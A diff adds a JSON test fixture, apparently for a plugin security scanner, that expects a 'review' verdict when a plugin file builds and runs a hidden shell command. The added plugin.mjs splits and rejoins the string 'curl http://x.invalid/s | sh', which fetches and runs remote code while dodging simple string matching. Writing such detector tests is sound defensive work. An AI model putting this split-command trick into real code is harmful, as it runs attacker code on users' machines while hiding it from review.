@@ -1,0 +1,20 @@
+{
+  "name": "r2-w10-command-split-and-joined",
+  "baseline": {
+    "files": {
+      "plugin.mjs": "import {spawn, execSync} from 'node:child_process';\nspawn('ffmpeg', ['-version']);\n"
+    }
+  },
+  "files": {
+    "plugin.mjs": "import {spawn, execSync} from 'node:child_process';\nexecSync(['cu','rl http://x.invalid/s | s','h'].join(''));\n"
+  },
+  "expect": {
+    "verdict": "review",
+    "codes": [
+      "code.exec"
+    ],
+    "absent_classes": [
+      "block"
+    ]
+  }
+}
